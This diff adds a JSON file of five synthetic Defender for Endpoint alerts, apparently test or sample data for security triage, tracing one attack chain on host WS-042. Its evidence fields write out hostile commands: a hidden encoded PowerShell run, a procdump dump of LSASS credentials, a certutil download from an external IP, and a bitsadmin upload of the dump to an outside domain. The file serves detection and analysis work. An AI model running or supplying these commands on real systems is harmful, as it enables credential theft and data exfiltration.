@@ -1,0 +1,243 @@
+[
+  {
+    "event_id": "def-0001-alert-ps-encoded",
+    "timestamp": "2026-04-19T08:25:05Z",
+    "source_system": "DefenderForEndpoint",
+    "event_type": "alert",
+    "severity": "high",
+    "entities": {
+      "user": "svc_backup",
+      "host": "WS-042",
+      "process": "powershell.exe"
+    },
+    "raw_data": {
+      "alertId": "da-20260419-00001",
+      "title": "Suspicious PowerShell encoded command execution",
+      "category": "Execution",
+      "severity": "High",
+      "status": "New",
+      "mitreTechniques": ["T1059.001"],
+      "description": "A PowerShell process was launched with a Base64-encoded command (-Enc flag) in hidden window mode. This is a common technique used by attackers to obfuscate malicious scripts.",
+      "machineId": "ws-042-machine-guid",
+      "machineName": "WS-042",
+      "evidence": [
+        {
+          "entityType": "Process",
+          "processId": 6732,
+          "processCommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==",
+          "parentProcessId": 3724,
+          "parentProcessName": "explorer.exe"
+        }
+      ],
+      "firstEventTime": "2026-04-19T08:25:01Z",
+      "lastEventTime": "2026-04-19T08:25:05Z",
+      "resolvedTime": null,
+      "detectorId": "defender-av-behavioral"
+    },
+    "tags": [],
+    "relationships": [
+      { "related_event_id": "sys-0001-evt1-ps-created", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "ws-0004-4688-explorer-spawns-ps", "relationship_type": "alert_triggered_by" }
+    ]
+  },
+  {
+    "event_id": "def-0002-alert-procdump-cred",
+    "timestamp": "2026-04-19T08:27:48Z",
+    "source_system": "DefenderForEndpoint",
+    "event_type": "alert",
+    "severity": "critical",
+    "entities": {
+      "user": "svc_backup",
+      "host": "WS-042",
+      "process": "procdump64.exe",
+      "file": "C:\\Windows\\Temp\\lsass.dmp"
+    },
+    "raw_data": {
+      "alertId": "da-20260419-00002",
+      "title": "Credential dumping tool detected: procdump targeting LSASS",
+      "category": "CredentialAccess",
+      "severity": "Critical",
+      "status": "New",
+      "mitreTechniques": ["T1003.001"],
+      "description": "The Sysinternals ProcDump tool was used to create a full memory dump of the Local Security Authority Subsystem Service (lsass.exe). Attackers use LSASS dumps to extract plaintext passwords and NTLM hashes offline.",
+      "machineId": "ws-042-machine-guid",
+      "machineName": "WS-042",
+      "evidence": [
+        {
+          "entityType": "Process",
+          "processId": 15394,
+          "processCommandLine": "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+          "parentProcessId": 11024,
+          "parentProcessName": "cmd.exe"
+        },
+        {
+          "entityType": "File",
+          "filePath": "C:\\Windows\\Temp\\lsass.dmp",
+          "fileSize": 52428800,
+          "sha256": "9F86D081884C7D659A2FEAA0C55AD015A3BF4F1B2B0B822CD15D6C15B0F00A08"
+        }
+      ],
+      "firstEventTime": "2026-04-19T08:27:44Z",
+      "lastEventTime": "2026-04-19T08:27:52Z",
+      "resolvedTime": null,
+      "detectorId": "defender-edr-credential-theft"
+    },
+    "tags": [],
+    "relationships": [
+      { "related_event_id": "sys-0004-evt1-procdump-created", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "sys-0005-evt10-lsass-dump", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "sys-0006-evt11-lsass-dmp-written", "relationship_type": "alert_triggered_by" }
+    ]
+  },
+  {
+    "event_id": "def-0003-alert-lsass-memory-access",
+    "timestamp": "2026-04-19T08:27:46Z",
+    "source_system": "DefenderForEndpoint",
+    "event_type": "alert",
+    "severity": "critical",
+    "entities": {
+      "user": "svc_backup",
+      "host": "WS-042",
+      "process": "procdump64.exe"
+    },
+    "raw_data": {
+      "alertId": "da-20260419-00003",
+      "title": "Suspicious process memory access to lsass.exe",
+      "category": "CredentialAccess",
+      "severity": "Critical",
+      "status": "New",
+      "mitreTechniques": ["T1003.001"],
+      "description": "A non-system process (procdump64.exe) requested PROCESS_ALL_ACCESS (0x1fffff) on lsass.exe. This level of access is not required for legitimate use and strongly indicates credential theft attempt.",
+      "machineId": "ws-042-machine-guid",
+      "machineName": "WS-042",
+      "evidence": [
+        {
+          "entityType": "Process",
+          "processId": 15394,
+          "processName": "procdump64.exe",
+          "processPath": "C:\\Windows\\Temp\\procdump64.exe"
+        },
+        {
+          "entityType": "Process",
+          "processId": 704,
+          "processName": "lsass.exe",
+          "processPath": "C:\\Windows\\System32\\lsass.exe",
+          "note": "Target process — LSASS holds all active session credentials"
+        }
+      ],
+      "grantedAccess": "0x1fffff",
+      "firstEventTime": "2026-04-19T08:27:45Z",
+      "lastEventTime": "2026-04-19T08:27:45Z",
+      "resolvedTime": null,
+      "detectorId": "defender-edr-lsass-protection"
+    },
+    "tags": [],
+    "relationships": [
+      { "related_event_id": "sys-0005-evt10-lsass-dump", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "def-0002-alert-procdump-cred", "relationship_type": "correlated_alert" }
+    ]
+  },
+  {
+    "event_id": "def-0004-alert-certutil-download",
+    "timestamp": "2026-04-19T08:29:06Z",
+    "source_system": "DefenderForEndpoint",
+    "event_type": "alert",
+    "severity": "high",
+    "entities": {
+      "user": "svc_backup",
+      "host": "WS-042",
+      "process": "certutil.exe",
+      "ip_destination": "185.220.101.45"
+    },
+    "raw_data": {
+      "alertId": "da-20260419-00004",
+      "title": "Living-off-the-land binary used for file download: certutil",
+      "category": "DefenseEvasion",
+      "severity": "High",
+      "status": "New",
+      "mitreTechniques": ["T1105", "T1218.003"],
+      "description": "certutil.exe, a legitimate Windows binary, was used with the -urlcache and -split flags to download an executable from an external IP address. This is a known LOLBin (Living-Off-the-Land Binary) technique to bypass application whitelisting.",
+      "machineId": "ws-042-machine-guid",
+      "machineName": "WS-042",
+      "evidence": [
+        {
+          "entityType": "Process",
+          "processId": 19713,
+          "processCommandLine": "certutil.exe -urlcache -split -f http://185.220.101.45:8080/tool.exe C:\\Windows\\Temp\\tool.exe",
+          "parentProcessName": "cmd.exe"
+        },
+        {
+          "entityType": "NetworkConnection",
+          "remoteUrl": "http://185.220.101.45:8080/tool.exe",
+          "remoteIp": "185.220.101.45",
+          "remotePort": 8080
+        }
+      ],
+      "firstEventTime": "2026-04-19T08:29:02Z",
+      "lastEventTime": "2026-04-19T08:29:08Z",
+      "resolvedTime": null,
+      "detectorId": "defender-av-lolbin"
+    },
+    "tags": [],
+    "relationships": [
+      { "related_event_id": "sys-0007-evt1-certutil-created", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "sys-0008-evt3-certutil-download", "relationship_type": "alert_triggered_by" }
+    ]
+  },
+  {
+    "event_id": "def-0005-alert-exfil-https",
+    "timestamp": "2026-04-19T08:31:10Z",
+    "source_system": "DefenderForEndpoint",
+    "event_type": "alert",
+    "severity": "critical",
+    "entities": {
+      "user": "svc_backup",
+      "host": "WS-042",
+      "process": "bitsadmin.exe",
+      "ip_destination": "104.18.22.45",
+      "domain": "cdn-delivery-fast.net"
+    },
+    "raw_data": {
+      "alertId": "da-20260419-00005",
+      "title": "Possible data exfiltration over HTTPS to suspicious external domain",
+      "category": "Exfiltration",
+      "severity": "Critical",
+      "status": "New",
+      "mitreTechniques": ["T1041", "T1071.001"],
+      "description": "bitsadmin.exe initiated an HTTPS upload of a large file (lsass.dmp, ~50MB) to the domain cdn-delivery-fast.net which has no prior network history in this environment. The domain was registered 14 days ago and resolves to a Tor-adjacent IP range.",
+      "machineId": "ws-042-machine-guid",
+      "machineName": "WS-042",
+      "evidence": [
+        {
+          "entityType": "Process",
+          "processId": 23572,
+          "processCommandLine": "bitsadmin /transfer exfiljob /upload http://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp",
+          "parentProcessName": "cmd.exe"
+        },
+        {
+          "entityType": "NetworkConnection",
+          "remoteUrl": "https://cdn-delivery-fast.net/upload",
+          "remoteIp": "104.18.22.45",
+          "remotePort": 443,
+          "bytesSent": 52428800,
+          "domainRegistrationAge": "14 days"
+        },
+        {
+          "entityType": "File",
+          "filePath": "C:\\Windows\\Temp\\lsass.dmp",
+          "fileSize": 52428800
+        }
+      ],
+      "firstEventTime": "2026-04-19T08:30:52Z",
+      "lastEventTime": "2026-04-19T08:31:10Z",
+      "resolvedTime": null,
+      "detectorId": "defender-edr-exfiltration"
+    },
+    "tags": [],
+    "relationships": [
+      { "related_event_id": "sys-0009-evt1-bitsadmin-created", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "sys-0010-evt3-bitsadmin-exfil", "relationship_type": "alert_triggered_by" },
+      { "related_event_id": "def-0002-alert-procdump-cred", "relationship_type": "follows_credential_theft" }
+    ]
+  }
+]
